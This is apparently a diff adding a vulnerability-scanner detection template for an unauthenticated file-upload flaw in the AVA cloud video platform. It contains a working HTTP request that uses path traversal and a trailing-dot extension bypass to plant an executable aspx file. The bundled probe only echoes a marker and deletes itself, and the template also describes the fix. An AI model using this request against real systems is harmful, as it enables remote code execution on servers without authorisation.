@@ -1,0 +1,94 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-aweiya-uploadfile-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+    - Method: POST
+      Url: /Services/WeikeCutOut/UploadFile.aspx?VideoGuid=/../../
+      Headers: 'Content-Type: multipart/form-data; boundary=TssPocAwy1'
+      PostData: "--TssPocAwy1\r\nContent-Disposition: form-data; name=\"file\"; filename=\"ts7f3a9c2e8b1d4p6.aspx.\"\r\nContent-Type: image/jpeg\r\n\r\n<%@ Page Language=\"C#\" %><%Response.Write(\"ts7f3a9c2e8b1d4p6\");System.IO.File.Delete(Request.PhysicalPath);%>\r\n--TssPocAwy1--\r\n"
+      AdditionalParams: ""
+      Remark: VideoGuid 穿越上传到 Web 根，文件名尾部点绕过 .aspx 黑名单；探针只回显标记并自删除
+      ExecuteCondition: ""
+    - Method: GET
+      Url: /ts7f3a9c2e8b1d4p6.aspx
+      Headers: ""
+      PostData: ""
+      AdditionalParams: ""
+      Remark: 回取探针文件，验证标记回显（文件已被自删除逻辑清理）
+      ExecuteCondition: ""
+MatchRules:
+    - MatchType: text
+      ResponseIndex: 1
+      Target: body
+      Condition: contains
+      Content: ts7f3a9c2e8b1d4p6
+      Logic: ""
+      SpecialRules: []
+    - MatchType: status
+      ResponseIndex: 1
+      Target: status
+      Condition: contains
+      Content: "200"
+      Logic: and
+      SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: 奥威亚
+Tags:
+    - upload
+    - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+    cn:
+        Name: 奥威亚云视频平台 UploadFile.aspx 任意文件上传（取回验证）
+        Description: |
+            奥威亚云视频平台 /Services/WeikeCutOut/UploadFile.aspx 接口未鉴权，VideoGuid 参数
+            可 /../../ 穿越控制落盘目录，文件名尾部加点（.aspx.）绕过扩展名过滤，落盘为可解析
+            的 aspx 文件。
+            判定依据（两步取回验证）：第 1 步上传只输出探测标记 ts7f3a9c2e8b1d4p6 并自删除的 aspx
+            探针，第 2 步 GET /ts7f3a9c2e8b1d4p6.aspx；只有 aspx 真的被解析执行、响应包含标记才判定
+            漏洞，误报率极低。
+            已知边界：仅适用 Windows/IIS 部署；探针执行一次即自删除。
+        Solution: |
+            对 UploadFile.aspx 做鉴权，VideoGuid 过滤路径分隔符，扩展名白名单校验。
+        AffectedProducts: ""
+    en:
+        Name: AVA Cloud Video Platform UploadFile.aspx Arbitrary File Upload (Fetch-back Verify)
+        Description: |
+            The unauthenticated /Services/WeikeCutOut/UploadFile.aspx endpoint of the AVA cloud video
+            platform allows /../../ traversal in VideoGuid and a trailing-dot filename (.aspx.) bypasses
+            the extension filter, producing a parsed aspx file.
+            Detection (two-step fetch-back): step 1 uploads a self-deleting aspx probe that only prints
+            the marker ts7f3a9c2e8b1d4p6, step 2 GETs /ts7f3a9c2e8b1d4p6.aspx; a hit requires the aspx to
+            actually execute and echo the marker.
+            Known limits: Windows/IIS deployments only; the probe self-deletes after one run.
+        Solution: |
+            Authenticate the endpoint, reject path separators in VideoGuid, and enforce an extension
+            whitelist.
+        AffectedProducts: ""
+PocType: ""
+AddTime: 0001-01-01T00:00:00Z
+References: ""
+TestConfig:
+    RequestSource: ""
+    ForceHttps: false
+    EngineNode: ""
+    RequestData: ""
+    ResponseData: ""
+PocNum: 0
+SearchText: ""
+Hash: ""
+Vip: 0
